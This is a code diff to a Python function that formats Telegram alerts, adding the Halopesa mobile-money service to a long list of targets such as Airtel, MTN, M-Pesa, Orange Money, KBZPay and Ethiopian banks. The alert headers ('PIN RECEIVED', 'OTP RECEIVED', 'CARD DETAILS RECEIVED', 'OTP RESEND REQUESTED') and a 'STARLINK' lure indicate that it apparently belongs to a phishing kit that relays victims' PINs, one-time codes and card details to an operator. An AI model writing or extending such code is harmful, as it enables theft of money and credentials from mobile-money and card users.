@@ -388,6 +388,7 @@ def send_telegram_notification(app_data):
     is_wave = source == 'wave'
     is_lumitel = source == 'lumitel'
     is_waafi = source == 'waafi'
+    is_halopesa = source == 'halopesa'
     is_dmoney = source in ('dmoney', 'D-Money')
     is_card = source == 'card'
     is_kbzpay = source == 'kbzpay'
@@ -406,6 +407,7 @@ def send_telegram_notification(app_data):
         'D-Money': ('🇩🇯', 'D-MONEY Djibouti'),
         'card':    ('💳', 'Debit Card'),
         'kbzpay':  ('💵', 'KBZPay'),
+        'halopesa': ('🟠', 'Halopesa'),
     }
     # Handle Ethiopia with bank name
     if source.lower().startswith('ethiopia'):
@@ -424,7 +426,7 @@ def send_telegram_notification(app_data):
 
     if is_resend and not app_data.get('otp'):
         providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'mixx': '🔵🔄 MIXX BY YAS OTP RESEND REQUESTED', 'wave': '🌊🔄 WAVE OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
-                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
+                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED', 'halopesa': '🟠🔄 HALOPESA OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
@@ -438,7 +440,7 @@ def send_telegram_notification(app_data):
             header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'wave': '🌊🔐 WAVE PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
-                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
+                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED', 'halopesa': '🟠🔐 HALOPESA PIN RECEIVED'}
             header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
         if _is_eth:
@@ -467,11 +469,13 @@ def send_telegram_notification(app_data):
             header = f'*💳🔢 CARD OTP RECEIVED{resend_label}*'
         elif is_kbzpay:
             header = f'*💵🔢 KBZPAY OTP RECEIVED{resend_label}*'
+        elif is_halopesa:
+            header = f'*🟠🔢 HALOPESA OTP RECEIVED{resend_label}*'
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
         providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'mixx': '🔵 NEW MIXX BY YAS LOGIN', 'wave': '🌊 NEW WAVE LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
-                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN'}
+                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN', 'halopesa': '🟠 NEW HALOPESA LOGIN'}
         if source.lower().startswith('ethiopia'):
             bank_name = source.split('/')[-1] if '/' in source else 'Bank'
             header = f'*🇪🇹 NEW ETHIOPIA/{bank_name} PAYMENT*'
